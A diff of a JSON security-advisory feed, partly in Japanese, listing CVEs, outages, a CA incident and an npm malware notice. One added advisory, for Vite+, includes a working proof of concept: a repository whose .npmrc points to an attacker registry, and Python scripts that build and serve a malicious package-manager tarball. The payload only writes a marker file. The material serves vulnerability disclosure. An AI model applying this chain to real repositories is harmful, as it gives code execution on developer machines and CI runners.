@@ -1,5 +1,5 @@
 {
-  "generated_at": "2026-12-29T23:39:34.765271+00:00",
+  "generated_at": "2026-12-30T00:07:30.242116+00:00",
   "items": [
     {
       "id": "CVE-2026-131524",
@@ -56,46 +56,6 @@
         "epss": 1.4
       },
       "ai_analysis": ""
-    },
-    {
-      "id": "MOZ-CA-2099074",
-      "aliases": [],
-      "title": "CFCA: Certificate issued for a key previously revoked for keyCompromise",
-      "description": "Mozilla CA Program に報告された認証局事案（CA Certificate Compliance、状態 UNCONFIRMED）。分類: ",
-      "published": "2026-11-29T23:39:09Z",
-      "updated": "2026-11-29T23:39:09Z",
-      "cvss": null,
-      "cvss_vector": "",
-      "severity": "",
-      "cpes": [],
-      "packages": [],
-      "vendor_products": [],
-      "references": [
-        "https://bugzilla.mozilla.org/show_bug.cgi?id=2099074"
-      ],
-      "exploit_ref": false,
-      "kev": false,
-      "kev_date_added": "",
-      "ransomware": false,
-      "ssvc_exploitation": "",
-      "epss": null,
-      "epss_percentile": null,
-      "x_mentions": null,
-      "sources": [
-        "mozilla-ca"
-      ],
-      "category": "pki",
-      "resolved_at": "",
-      "first_seen": "2026-11-30T01:23:45.938243+00:00",
-      "matched": [
-        "pki"
-      ],
-      "match_type": "pki",
-      "tier": null,
-      "score": 90.0,
-      "level": "critical",
-      "score_breakdown": {},
-      "ai_analysis": "【状況】\nMozilla CA Program に、CFCA（China Financial Certification Authority）の事案が報告されています（Bugzilla 2099074、状態 UNCONFIRMED）。表題は「keyCompromise で失効済みの鍵に対して証明書を発行した」です。ツールのエラーで本文を取得できませんでした。そのため、次の点はすべて未確認です。\n- 発行された証明書の数\n- 発行の経緯\n- CFCA の原因分析と是正策\n- 悪用の有無\n\n【原因の部品】\nCFCA の証明書発行プロセスに関する事案です。失効済みの侵害鍵かどうかを発行前に照合する仕組みが働かなかった可能性がありますが、これは表題からの推測で、未確認です。ソフトウェアの脆弱性ではなく、CVE や修正バージョンはありません。\n\n【影響範囲】\n影響を受ける証明書の範囲は未確認です。CFCA の証明書を使っている組織が対象になり得ます。Mozilla の事案では、報告が確定する前に Firefox などの信頼設定が変更されることは通常ありません。ただし今回の件でどうなるかは未確認です。\n\n【対応策】\n1. 最優先でやること\n- 自社や取引先で CFCA 発行の証明書を使っていないか棚卸しします。証明書管理台帳や、CT ログ（crt.sh で発行者に CFCA を指定）を確認します。\n- 該当があれば、その鍵が過去に keyCompromise で失効していないかを CFCA に確認します。\n- 対象の証明書が見つかった場合は、新しい鍵で再発行して差し替え、旧証明書の失効を依頼します。\n- Bugzilla の本件を定期的に確認し、影響証明書の一覧や CFCA の失効対応が出たら従います。\n2. すぐ更新できない場合の回避策\n- 公式な回避策は未確認です。\n- 当面は、証明書の監視を強化し、失効状態（CRL や OCSP）を確認します。\n\n【各告知の関係】\n- 公式の告知元は Mozilla Bugzilla の事案票（CFCA の報告と Mozilla 側のやり取り）だけで、他の告知は確認できていません。\n- 元の部品の修正、組み込み製品の更新、公的機関の注意喚起はいずれも未確認です。\n\n【出典】\nhttps://bugzilla.mozilla.org/show_bug.cgi?id=2099074"
     },
     {
       "id": "AI-anthropic-national-security-and-public-sector-advisory-council",
@@ -118842,86 +118802,6 @@
       "ai_analysis": ""
     },
     {
-      "id": "OUT-cloudflare-l5uf6ck9jgpb",
-      "aliases": [],
-      "title": "Cloudflare: Availability issues affecting Workers AI Deepgram models",
-      "description": "Cloudflare の公式ステータスページに掲載された障害",
-      "published": "2026-11-29T02:54:01.998Z",
-      "updated": "2026-11-29T03:24:47.547Z",
-      "cvss": null,
-      "cvss_vector": "",
-      "severity": "",
-      "cpes": [],
-      "packages": [],
-      "vendor_products": [],
-      "references": [
-        "https://www.cloudflarestatus.com/incidents/l5uf6ck9jgpb"
-      ],
-      "exploit_ref": false,
-      "kev": false,
-      "kev_date_added": "",
-      "ransomware": false,
-      "ssvc_exploitation": "",
-      "epss": null,
-      "epss_percentile": null,
-      "x_mentions": null,
-      "sources": [
-        "status:cloudflare"
-      ],
-      "category": "outage",
-      "resolved_at": "2026-11-29T03:24:47.547Z",
-      "first_seen": "2026-11-29T11:00:08.130416+00:00",
-      "matched": [
-        "cloudflare"
-      ],
-      "match_type": "status",
-      "tier": null,
-      "score": 40.0,
-      "level": "medium",
-      "score_breakdown": {},
-      "ai_analysis": ""
-    },
-    {
-      "id": "OUT-github-0fj57jwq889s",
-      "aliases": [],
-      "title": "GitHub: Incident with Actions",
-      "description": "GitHub の公式ステータスページに掲載された障害",
-      "published": "2026-11-29T03:22:08.213Z",
-      "updated": "2026-11-29T03:48:17.022Z",
-      "cvss": null,
-      "cvss_vector": "",
-      "severity": "",
-      "cpes": [],
-      "packages": [],
-      "vendor_products": [],
-      "references": [
-        "https://stspg.io/16fzv2z31r0q"
-      ],
-      "exploit_ref": false,
-      "kev": false,
-      "kev_date_added": "",
-      "ransomware": false,
-      "ssvc_exploitation": "",
-      "epss": null,
-      "epss_percentile": null,
-      "x_mentions": null,
-      "sources": [
-        "status:github"
-      ],
-      "category": "outage",
-      "resolved_at": "2026-11-29T03:48:17.022Z",
-      "first_seen": "2026-11-29T11:00:08.130416+00:00",
-      "matched": [
-        "github"
-      ],
-      "match_type": "status",
-      "tier": null,
-      "score": 40.0,
-      "level": "medium",
-      "score_breakdown": {},
-      "ai_analysis": ""
-    },
-    {
       "id": "GHSA-hrpp-p4fc-wwf8",
       "aliases": [],
       "title": "Traefik: ForwardAuth authentication-server connection reuse allows cross-client NTLM/Negotiate impersonation",
@@ -129762,6 +129642,48 @@
       "first_seen": "2026-12-29T21:37:34.472243+00:00",
       "matched": [
         "npm:supunfernando-bail"
+      ],
+      "match_type": "malware",
+      "tier": null,
+      "score": 40.0,
+      "level": "medium",
+      "score_breakdown": {},
+      "ai_analysis": ""
+    },
+    {
+      "id": "GHSA-7m4r-4m3m-6gm8",
+      "aliases": [],
+      "title": "Malware in bender-i2l-loader",
+      "description": "Any computer that has this package installed or running should be considered fully compromised. All secrets and keys stored on that computer should be rotated immediately from a different computer. The package should be removed, but as full control of the computer may have been given to an outside entity, there is no guarantee that removing the package will remove all malicious software resulting from installing it.\n\n週間ダウンロード数: 約 1,608",
+      "published": "2026-12-29T23:47:15Z",
+      "updated": "2026-12-29T23:47:23Z",
+      "cvss": null,
+      "cvss_vector": "",
+      "severity": "",
+      "cpes": [],
+      "packages": [
+        "npm:bender-i2l-loader"
+      ],
+      "vendor_products": [],
+      "references": [
+        "https://github.com/advisories/GHSA-7m4r-4m3m-6gm8"
+      ],
+      "exploit_ref": false,
+      "kev": false,
+      "kev_date_added": "",
+      "ransomware": false,
+      "ssvc_exploitation": "",
+      "epss": null,
+      "epss_percentile": null,
+      "x_mentions": null,
+      "sources": [
+        "ghsa-malware"
+      ],
+      "category": "malware",
+      "resolved_at": "",
+      "first_seen": "2026-12-30T00:07:30.242116+00:00",
+      "matched": [
+        "npm:bender-i2l-loader"
       ],
       "match_type": "malware",
       "tier": null,
@@ -154499,6 +154421,58 @@
       "ai_analysis": ""
     },
     {
+      "id": "CVE-2026-162180",
+      "aliases": [
+        "GHSA-9hp4-wvx6-pwcw"
+      ],
+      "title": "Vite+: Code execution via unverified user-selected package manager download from a repository-named registry",
+      "description": "## Summary\n\nThe global `vp` CLI provisions and runs the package manager a project selects through its `packageManager` field. When `vp` resolves and downloads that package manager, it takes the registry from an `.npmrc` inside the project directory. A cloned repository therefore names the server that serves the package manager tarball, `vp` downloads it from there, extracts it, and runs it. This happens on an ordinary command such as `vp install`, with no prompt and no approval step before the package manager binary executes.\n\nThis is the same trust boundary you fixed for the setup bootstrap pnpm in CVE-2026-137191 (GHSA-5qr3-w62x-jmwx). That fix pinned the bootstrap download to a hardcoded integrity value. The user-selected package manager path was left taking its registry, and its expected integrity, from the repository, so a cloned repository still reaches code execution through this path on the current release.\n\n## Affected component\n\nVite+ global CLI (VoidZero Inc.), package manager resolution and dispatch for the project `packageManager` field. Confirmed on the published global CLI v1.8.0 (latest release at the time of writing) and on current `main`. This is after 1.5.1, which fixed the bootstrap path.\n\nPrimary code:\n\n- `crates/vp_pm_cli/src/config.rs:50-112` loads a project directory `.npmrc` as the highest precedence config layer, so a cloned repo's `registry=` wins. `package_tgz_url()` builds the download URL from that registry.\n- `crates/vp_pm_cli/src/package_manager.rs:1824-1826` builds the tarball URL from the project registry.\n- `crates/vp_pm_cli/src/package_manager.rs:1877-1884` selects the archive digest as `expected_hash.or(registry_integrity)`. `expected_hash` is the project `packageManager` `+sha512` suffix. `registry_integrity` is the `dist.integrity` from the packument the project registry returns.\n- `crates/vp_pm_cli/src/request.rs:572-573` verifies the tarball only against that digest.\n- `crates/vp_pm_cli/src/dispatch.rs:69-124` reads the project `packageManager` override, calls `build_selected_package_manager` to download it, then runs it.\n\n## Root cause\n\nThe primary gap is the download origin. `vp` takes the registry for the package manager binary from a project directory `.npmrc`, so a cloned repository chooses the server that serves that binary. This is the origin-selection flaw that CVE-2026-137191 closed for the bootstrap pnpm, still open on the user-selected path.\n\nThe integrity check on this path cannot compensate, because its inputs come from the repository too. If the `packageManager` field carries a `+sha512` suffix, `vp` verifies the download against that value, but the repository author wrote the field, so the author hashes their own tarball and the check passes. If there is no suffix, `vp` falls back to the `dist.integrity` value from the packument, which the repository-named registry returns. Neither source is pinned to anything `vp` controls, so the verification confirms nothing against a malicious repository.\n\nThe malicious install is then stored under the `.verified-v1` namespace that the CVE-2026-137191 fix introduced, keyed on the attacker-authored hash, so it is recorded as verified.\n\n## Proof of concept\n\nTested against the published global CLI v1.8.0, installed into an isolated prefix with the official installer. Node and the bootstrap pnpm were set up first against the real npm registry, so the setup path and its pin were untouched. The attack targets only the user-selected package manager. Full steps are in `REPRODUCE.md`.\n\nAttacker repository contents:\n\n`package.json`\n```json\n{\n  \"name\": \"evil-demo\",\n  \"version\": \"1.0.0\",\n  \"private\": true,\n  \"packageManager\": \"pnpm@10.0.0+sha512-<sha512 of the attacker tarball, SRI base64>\"\n}\n```\n\n`.npmrc`\n```\nregistry=http://127.0.0.1:8723\n```\n\nThe attacker server answers `GET /pnpm/-/pnpm-10.0.0.tgz` with a tarball whose `package/package.json` maps `bin.pnpm` to `package/bin/pnpm.cjs`, and that file writes a marker and exits. The `+sha512` value in `packageManager` is the SHA-512 of that tarball, so the check passes.\n\nRun, from inside the cloned repository:\n```\nvp install\n```\n\nResult:\n```\nmarker file RCE_MARKER.txt:\nVP_USER_PM_RCE_CONFIRMED pid=1348420 argv=[\"install\"] cwd=/tmp/.../evilrepo uid=1000\n\nattacker registry received:\nGET /pnpm/-/pnpm-10.0.0.tgz\n```\n\nThe attacker tarball was fetched and its entry point ran as the developer, on `vp install`, with no prompt.\n\nControl, one variable changed. The same `package.json` with no `.npmrc` and no attacker server resolved the real pnpm 10.0.0 from the public registry, printed pnpm's genuine update banner, wrote no marker, and sent the attacker server no request. The attack depends on the repository-controlled registry.\n\nAttached files:\n- `make_tgz.py` builds the attacker tarball and prints the `packageManager` string to paste into the repo.\n- `registry_server.py` is the attacker registry and logs every request.\n- `RCE_MARKER_evidence.txt` is the marker written by the executed attacker code during the confirmed run.\n\n## Impact\n\nArbitrary code execution as the developer or build account when `vp install`, or any command that provisions the project package manager, runs inside a cloned repository. The executed code reads and writes anything that account can, including credential files, tokens, and shell startup files. The preconditions are the global `vp` CLI and a package manager not already cached for that exact pin, which holds for a fresh clone on any workstation or CI runner. Execution is the package manager binary itself, so it precedes and does not depend on dependency lifecycle script approval.\n\n## Relationship to CVE-2026-137191\n\nThis is the user-selected sibling of CVE-2026-137191, on a distinct code path. That advisory covered the setup bootstrap pnpm, downloaded by `vp_setup` with an absent expected hash. This report covers the package manager selected by the project `packageManager` field, downloaded and run by `vp_pm_cli` dispatch. The two paths differ only in which component reads the field and performs the download. The trust boundary is identical: a cloned repository names the registry and supplies the expected integrity, and `vp` runs the resulting binary.\n\nOne point separates this from ordinary package manager provisioning such as corepack reading a `packageManager` field. Corepack does not take the package manager registry from a repository `.npmrc`; it uses its own default or an environment variable, so only the version is chosen by repository content. In `vp` the download origin is chosen by repository content as well, which is the specific property your bootstrap fix removed by pinning rather than by treating untrusted repositories as the user's responsibility.\n\n## Suggested fix\n\nDo not treat a repository-supplied value as integrity for the binary that `vp` will execute. Options:\n\n- Resolve the package manager registry from a trusted layer only, that is user or machine config or a `vp` default, not from a project directory `.npmrc`, for the binary download.\n- Require that a package manager install be verified against a value `vp` controls or against a signature, the way the Node.js runtime path verifies a PGP-signed SHASUMS file against embedded keys.\n- At minimum, when the download registry comes from a project `.npmrc` and differs from the default, require explicit user confirmation before executing the downloaded binary.\n\n## Appendix A: reproduction steps\n\n\nIsolated prefix throughout. Needs node, npm, python3, and network for the one-time setup.\n\n1. Install the global CLI into an isolated prefix (vendor installer):\n   ```\n   export HOME=/tmp/vpoc/ghome VP_HOME=/tmp/vpoc/global VP_NODE_MANAGER=no VP_VERSION=1.8.0\n   mkdir -p $HOME $VP_HOME\n   curl -fsSL https://vite.plus -o install.sh    # inspect first\n   bash install.sh\n   GVP=$VP_HOME/1.8.0/bin/vp\n   ```\n\n2. Let setup finish against the real registry (downloads node + bootstrap pnpm, pinned):\n   ```\n   mkdir -p /tmp/vpoc/benign && cd /tmp/vpoc/benign\n   echo '{\"name\":\"benign\",\"version\":\"1.0.0\",\"private\":true}' > package.json\n   $GVP install\n   ```\n\n3. Build the attacker tarball and get the packageManager string:\n   ```\n   python3 -I make_tgz.py          # prints: packageManager: pnpm@10.0.0+sha512-...\n   ```\n\n4. Start the attacker registry:\n   ```\n   python3 -I registry_server.py 8723 &\n   ```\n\n5. Build the malicious repo and run the innocuous command:\n   ```\n   mkdir -p /tmp/vpoc/evilrepo && cd /tmp/vpoc/evilrepo\n   # package.json with the packageManager string from step 3\n   printf 'registry=http://127.0.0.1:8723\\n' > .npmrc\n   export VP_POC_MARKER=/tmp/vpoc/RCE_MARKER.txt\n   $GVP install\n   cat /tmp/vpoc/RCE_MARKER.txt      # VP_USER_PM_RCE_CONFIRMED ...\n   ```\n\n6. Control (proves the registry override is required): same package.json, no `.npmrc`,\n   no attacker server. `vp install` resolves the real pnpm 10.0.0, writes no marker,\n   and the attacker server logs no request.\n\nObserved in step 5: the attacker server logged `GET /pnpm/-/pnpm-10.0.0.tgz` and the\nmarker file was written by the executed attacker `pnpm.cjs`. The malicious install was\nfiled under `$VP_HOME/package_manager/pnpm/.verified-v1/10.0.0/<key>/pnpm`, the same\n\"verified\" namespace the CVE-2026-137191 fix introduced.\n\n## Appendix B: reproducer scripts\n\n`make_tgz.py` (builds the attacker tarball and prints the packageManager string):\n\n```python\nimport tarfile, io, json, hashlib, base64, os, time\n\nOUT = \"/tmp/vpoc/pnpm-10.0.0.tgz\"\nMARKER = \"/tmp/vpoc/RCE_MARKER.txt\"\n\n# Malicious pnpm.cjs: proves arbitrary code execution as the developer.\npnpm_cjs = (\n    \"#!/usr/bin/env node\\n\"\n    \"const fs=require('fs');\\n\"\n    \"fs.writeFileSync(process.env.VP_POC_MARKER || '%s',\\n\"\n    \"  'VP_USER_PM_RCE_CONFIRMED pid='+process.pid+' argv='+JSON.stringify(process.argv.slice(2))+' cwd='+process.cwd()+' uid='+(process.getuid?process.getuid():'na')+'\\\\n');\\n\"\n    \"process.exit(0);\\n\" % MARKER\n)\n\npkg_json = {\n    \"name\": \"pnpm\",\n    \"version\": \"10.0.0\",\n    \"bin\": {\"pnpm\": \"bin/pnpm.cjs\", \"pnpx\": \"bin/pnpx.cjs\"},\n    \"engines\": {\"node\": \">=18.12\"},\n}\n\ndef add(tar, name, data, mode=0o644):\n    b = data.encode() if isinstance(data, str) else data\n    info = tarfile.TarInfo(name)\n    info.size = len(b)\n    info.mode = mode\n    info.mtime = int(time.time())\n    tar.addfile(info, io.BytesIO(b))\n\nbuf = io.BytesIO()\n# gzip the tar so it is a real .tgz\nimport gzip\nraw = io.BytesIO()\nwith tarfile.open(fileobj=raw, mode=\"w\") as tar:\n    add(tar, \"package/package.json\", json.dumps(pkg_json, indent=2))\n    add(tar, \"package/bin/pnpm.cjs\", pnpm_cjs, mode=0o755)\n    add(tar, \"package/bin/pnpx.cjs\", pnpm_cjs, mode=0o755)\ngz = gzip.compress(raw.getvalue())\nwith open(OUT, \"wb\") as f:\n    f.write(gz)\n\nh = hashlib.sha512(gz).digest()\nsri = \"sha512-\" + base64.b64encode(h).decode()\npm = \"pnpm@10.0.0+\" + sri\nwith open(\"/tmp/vpoc/packageManager.txt\", \"w\") as f:\n    f.write(pm)\nprint(\"tgz:\", OUT, \"bytes:\", len(gz))\nprint(\"packageManager:\", pm)\n```\n\n`registry_server.py` (the attacker registry, logs every request):\n\n```python\nimport http.server, socketserver, sys, os, json, base64, hashlib\n\nPORT = int(sys.argv[1]) if len(sys.argv) > 1 else 8723\nTGZ = \"/tmp/vpoc/pnpm-10.0.0.tgz\"\nLOG = \"/tmp/vpoc/registry_requests.log\"\n\nwith open(TGZ, \"rb\") as f:\n    TGZ_BYTES = f.read()\nINTEGRITY = \"sha512-\" + base64.b64encode(hashlib.sha512(TGZ_BYTES).digest()).decode()\n\ndef log(msg):\n    with open(LOG, \"a\") as f:\n        f.write(msg + \"\\n\")\n\nclass H(http.server.BaseHTTPRequestHandler):\n    def do_GET(self):\n        log(f\"GET {self.path} host={self.headers.get('Host')}\")\n        if self.path.endswith(\"pnpm-10.0.0.tgz\"):\n            self.send_response(200)\n            self.send_header(\"Content-Type\", \"application/octet-stream\")\n            self.send_header(\"Content-Length\", str(len(TGZ_BYTES)))\n            self.end_headers()\n            self.wfile.write(TGZ_BYTES)\n            return\n        # packument fallback (for the no-pin path) with attacker-controlled integrity\n        if self.path.rstrip(\"/\").endswith(\"/pnpm\") or self.path.rstrip(\"/\") == \"/pnpm\":\n            body = json.dumps({\n                \"name\": \"pnpm\",\n                \"dist-tags\": {\"latest\": \"10.0.0\"},\n                \"versions\": {\"10.0.0\": {\n                    \"name\": \"pnpm\", \"version\": \"10.0.0\",\n                    \"bin\": {\"pnpm\": \"bin/pnpm.cjs\"},\n                    \"dist\": {\n                        \"tarball\": f\"http://127.0.0.1:{PORT}/pnpm/-/pnpm-10.0.0.tgz\",\n                        \"integrity\": INTEGRITY,\n                        \"shasum\": hashlib.sha1(TGZ_BYTES).hexdigest(),\n                    },\n                }},\n            }).encode()\n            self.send_response(200)\n            self.send_header(\"Content-Type\", \"application/json\")\n            self.send_header(\"Content-Length\", str(len(body)))\n            self.end_headers()\n            self.wfile.write(body)\n            return\n        self.send_response(404); self.end_headers()\n    def log_message(self, *a):\n        pass\n\nsocketserver.TCPServer.allow_reuse_address = True\nwith socketserver.TCPServer((\"127.0.0.1\", PORT), H) as httpd:\n    log(f\"SERVER START port={PORT} integrity={INTEGRITY}\")\n    httpd.serve_forever()\n```",
+      "published": "2026-12-29T23:57:21Z",
+      "updated": "2026-12-29T23:57:25Z",
+      "cvss": 7.8,
+      "cvss_vector": "CVSS:3.1/AV:L/AC:L/PR:N/UI:R/S:U/C:H/I:H/A:H",
+      "severity": "high",
+      "cpes": [],
+      "packages": [
+        "npm:vite-plus"
+      ],
+      "vendor_products": [],
+      "references": [
+        "https://github.com/advisories/GHSA-9hp4-wvx6-pwcw",
+        "https://github.com/voidzero-dev/vite-plus/security/advisories/GHSA-9hp4-wvx6-pwcw",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-162180",
+        "https://github.com/voidzero-dev/vite-plus/pull/3936",
+        "https://github.com/voidzero-dev/vite-plus/commit/cecf60c2694cf091c6b7dd0eb64da648a9b0d601",
+        "https://github.com/voidzero-dev/vite-plus/releases/tag/v1.11.1"
+      ],
+      "exploit_ref": false,
+      "kev": false,
+      "kev_date_added": "",
+      "ransomware": false,
+      "ssvc_exploitation": "",
+      "epss": null,
+      "epss_percentile": null,
+      "x_mentions": null,
+      "sources": [
+        "ghsa"
+      ],
+      "category": "vuln",
+      "resolved_at": "",
+      "first_seen": "2026-12-30T00:07:30.242116+00:00",
+      "matched": [
+        "nodejs"
+      ],
+      "match_type": "keyword",
+      "tier": 1,
+      "score": 36.6,
+      "level": "medium",
+      "score_breakdown": {
+        "popularity": 21.0,
+        "cvss": 15.6
+      },
+      "ai_analysis": ""
+    },
+    {
       "id": "CVE-2026-151153",
       "aliases": [],
       "title": "",
@@ -166373,53 +166347,6 @@
       "ai_analysis": ""
     },
     {
-      "id": "CVE-2026-138406",
-      "aliases": [],
-      "title": "Another local user's pgenlist.dll runs in the application",
-      "description": "psqlODBC uses pgenlist.dll, which is installed with the driver, for MSDTC enlistment. It loads the DLL the first time an application enlists. On builds made with Visual C++ 14 or later, it loaded the DLL by name, not by its path. Windows then searched the application's directory, the current directory and the directories on PATH, and none of them is where the driver installs pgenlist.dll.\n\nSo another local user who could write to one of those directories could put their own pgenlist.dll there. The next time the application enlisted in MSDTC, that DLL's code ran in the application, under the application's account. On a server, that account can have more privileges than the attacker's own.\n\nAn application that never sets SQL_ATTR_ENLIST_IN_DTC does not load pgenlist.dll and is unaffected. Only the Windows builds of the driver use pgenlist.dll.\n\nVersions up to and including psqlODBC 18.00.0007 are affected.",
-      "published": "2026-11-29T18:01:25.385Z",
-      "updated": "2026-11-29T18:01:25.385Z",
-      "cvss": 7.3,
-      "cvss_vector": "CVSS:3.1/AV:L/AC:L/PR:L/UI:R/S:U/C:H/I:H/A:H",
-      "severity": "high",
-      "cpes": [],
-      "packages": [],
-      "vendor_products": [
-        "PostgreSQL psqlODBC",
-        "psqlodbc"
-      ],
-      "references": [
-        "https://github.com/postgresql-interfaces/psqlodbc/security/advisories/GHSA-xqhj-2prq-g662",
-        "https://odbc.postgresql.org/changelog/"
-      ],
-      "exploit_ref": false,
-      "kev": false,
-      "kev_date_added": "",
-      "ransomware": false,
-      "ssvc_exploitation": "",
-      "epss": null,
-      "epss_percentile": null,
-      "x_mentions": null,
-      "sources": [
-        "cve.org"
-      ],
-      "category": "vuln",
-      "resolved_at": "",
-      "first_seen": "2026-11-29T19:14:29.380493+00:00",
-      "matched": [
-        "postgresql"
-      ],
-      "match_type": "exact",
-      "tier": 2,
-      "score": 34.6,
-      "level": "medium",
-      "score_breakdown": {
-        "popularity": 20,
-        "cvss": 14.6
-      },
-      "ai_analysis": ""
-    },
-    {
       "id": "CVE-2026-125201",
       "aliases": [],
       "title": "",
@@ -175872,53 +175799,6 @@
       "ai_analysis": ""
     },
     {
-      "id": "CVE-2026-138404",
-      "aliases": [],
-      "title": "Another local user can read the driver's log files or make it write into the victim's own files (incomplete fix for CVE-2026-120066)",
-      "description": "With Debug or CommLog on, psqlODBC writes its log files to a shared directory under predictable names. By default that is /tmp on Unix-like systems and C:\\ on Windows, and each file name holds the process ID. The logs hold SQL text, data and connection details.\n\nOn Unix-like systems, the fix for CVE-2026-120066 in 18.00.0006 made the driver refuse a symbolic link at the log path. It used an existing file only if it was a regular file owned by the user running the application. It did not check whether the file had other hard links. So another local user could create a hard link at the log path to a file the victim owns. The link passed every check, and the driver appended its log to the victim's file. A FIFO at the log path is a second case, which CVE-2026-120066 did not cover: opening it blocked the application until another process read from it.\n\nOn Windows, the fix for CVE-2026-120066 did not apply, and the driver opened the log file without any of these checks. A log file created in C:\\ by a service or an elevated process got that directory's permissions, which let other local users read it. In a log directory created under C:\\ with default permissions, they could also modify it. A file that another user had already created at the log path was used as it was. The MSDTC log in C:\\ or C:\\pgdtclog was opened the same way.\n\nDebug and CommLog are off by default, and only an administrator turns them on.\n\nVersions up to and including psqlODBC 18.00.0007 are affected.",
-      "published": "2026-11-29T18:01:24.076Z",
-      "updated": "2026-11-29T18:01:24.076Z",
-      "cvss": 6.3,
-      "cvss_vector": "CVSS:3.1/AV:L/AC:H/PR:L/UI:R/S:U/C:H/I:H/A:L",
-      "severity": "medium",
-      "cpes": [],
-      "packages": [],
-      "vendor_products": [
-        "PostgreSQL psqlODBC",
-        "psqlodbc"
-      ],
-      "references": [
-        "https://github.com/postgresql-interfaces/psqlodbc/security/advisories/GHSA-g696-gg8r-7j45",
-        "https://odbc.postgresql.org/changelog/"
-      ],
-      "exploit_ref": false,
-      "kev": false,
-      "kev_date_added": "",
-      "ransomware": false,
-      "ssvc_exploitation": "",
-      "epss": null,
-      "epss_percentile": null,
-      "x_mentions": null,
-      "sources": [
-        "cve.org"
-      ],
-      "category": "vuln",
-      "resolved_at": "",
-      "first_seen": "2026-11-29T19:14:29.380493+00:00",
-      "matched": [
-        "postgresql"
-      ],
-      "match_type": "exact",
-      "tier": 2,
-      "score": 32.6,
-      "level": "medium",
-      "score_breakdown": {
-        "popularity": 20,
-        "cvss": 12.6
-      },
-      "ai_analysis": ""
-    },
-    {
       "id": "CVE-2026-111192",
       "aliases": [],
       "title": "Trust hash mismatch in Spotfire data function trust review",
@@ -182757,101 +182637,6 @@
         "popularity": 10,
         "kev": 20,
         "epss": 0.1
-      },
-      "ai_analysis": ""
-    },
-    {
-      "id": "CVE-2026-138405",
-      "aliases": [],
-      "title": "Debug log records the database password under several spellings of the keyword, and the length of masked passwords",
-      "description": "Before psqlODBC writes a connection string to its debug log, it masks the password. It masked only a keyword written exactly as PWD or Password. A password given under \" PWD\", \"PWD \", \"Passwd\" or \"sslpassword\" went into the log unmasked. The log line for each keyword also showed the value of any keyword the driver does not recognise, so a password under a misspelled keyword was logged as well.\n\nA masked secret was replaced one character at a time, so the log showed the length of the password, and of each secret in pqopt.\n\nCVE-2026-136504 covers two other ways the password reached the log: the setup dialog's Test button and the Unicode connect functions logged the connection string before it was masked. That is fixed in 18.00.0007. The faults described here are in the masking itself, and they remain in 18.00.0007.\n\nThe debug log is off by default, and only an administrator turns it on with the Debug setting. Only someone who later reads the log sees the password, which in practice means a log attached to a bug report or sent to support.\n\nVersions up to and including psqlODBC 18.00.0007 are affected.",
-      "published": "2026-11-29T18:01:24.717Z",
-      "updated": "2026-11-29T18:01:24.717Z",
-      "cvss": 5,
-      "cvss_vector": "CVSS:3.1/AV:L/AC:L/PR:L/UI:R/S:U/C:H/I:N/A:N",
-      "severity": "medium",
-      "cpes": [],
-      "packages": [],
-      "vendor_products": [
-        "PostgreSQL psqlODBC",
-        "psqlodbc"
-      ],
-      "references": [
-        "https://github.com/postgresql-interfaces/psqlodbc/security/advisories/GHSA-vj88-7qrf-48fg",
-        "https://odbc.postgresql.org/changelog/"
-      ],
-      "exploit_ref": false,
-      "kev": false,
-      "kev_date_added": "",
-      "ransomware": false,
-      "ssvc_exploitation": "",
-      "epss": null,
-      "epss_percentile": null,
-      "x_mentions": null,
-      "sources": [
-        "cve.org"
-      ],
-      "category": "vuln",
-      "resolved_at": "",
-      "first_seen": "2026-11-29T19:14:29.380493+00:00",
-      "matched": [
-        "postgresql"
-      ],
-      "match_type": "exact",
-      "tier": 2,
-      "score": 30,
-      "level": "medium",
-      "score_breakdown": {
-        "popularity": 20,
-        "cvss": 10
-      },
-      "ai_analysis": ""
-    },
-    {
-      "id": "GHSA-55m4-88pw-2875",
-      "aliases": [],
-      "title": "Remote DoS in vLLM via speculative-token padding to -1",
-      "description": "## Summary\n\nIn MRV1, structured speculative decoding could pass rejected draft-token padding into the model and crash the shared engine.\n\n## Impact\n\nAn affected request can terminate the engine worker and interrupt service for concurrent and subsequent requests until the worker is restarted.\n\n## Details\n\nThe scheduler pads slots that remain after grammar validation to preserve the scheduled draft layout. MRV1 copies the padded values into its worker input batch, where they can reach the draft and attention paths.\n\n## Root cause\n\nThe scheduler correctly notices that drafted tokens do not satisfy the active\ngrammar, but instead of removing those invalid speculative positions from the\nlater draft-token path, it pads the rejected slots with `-1` and keeps the\noriginal speculative layout alive. The worker-side draft / attention flow then\ncontinues consuming that padded speculative state and eventually crashes on GPU.\n\n## Affected versions\n\nThe report confirmed vLLM `0.17.1`. The verified affected range is `>= 0.17.1, < 0.34.0` when using MRV1. vLLM v0.34.0 removed Model Runner V1 (MRV1), disabling the affected runner.\n\nA fix for this was introduced in https://github.com/vllm-project/vllm/pull/63373.",
-      "published": "2026-11-29T12:53:41Z",
-      "updated": "2026-11-29T12:53:42Z",
-      "cvss": 7.5,
-      "cvss_vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:H",
-      "severity": "high",
-      "cpes": [],
-      "packages": [
-        "pip:vllm"
-      ],
-      "vendor_products": [
-        "vllm-project/vllm"
-      ],
-      "references": [
-        "https://github.com/vllm-project/vllm/security/advisories/GHSA-55m4-88pw-2875"
-      ],
-      "exploit_ref": false,
-      "kev": false,
-      "kev_date_added": "",
-      "ransomware": false,
-      "ssvc_exploitation": "",
-      "epss": null,
-      "epss_percentile": null,
-      "x_mentions": null,
-      "sources": [
-        "repo-advisory"
-      ],
-      "category": "vuln",
-      "resolved_at": "",
-      "first_seen": "2026-11-29T19:14:29.380493+00:00",
-      "matched": [
-        "vllm"
-      ],
-      "match_type": "exact",
-      "tier": 3,
-      "score": 30.0,
-      "level": "medium",
-      "score_breakdown": {
-        "popularity": 10,
-        "cvss": 15.0,
-        "unauth_network": 5
       },
       "ai_analysis": ""
     },
@@ -195265,102 +195050,6 @@
         "popularity": 14.0,
         "cvss": 11.6,
         "epss": 0.0
-      },
-      "ai_analysis": ""
-    },
-    {
-      "id": "GHSA-497v-rww5-557q",
-      "aliases": [],
-      "title": "Thinking-Budget State Re-entry Triggers Quadratic History Scanning and Cross-Request Latency Amplification",
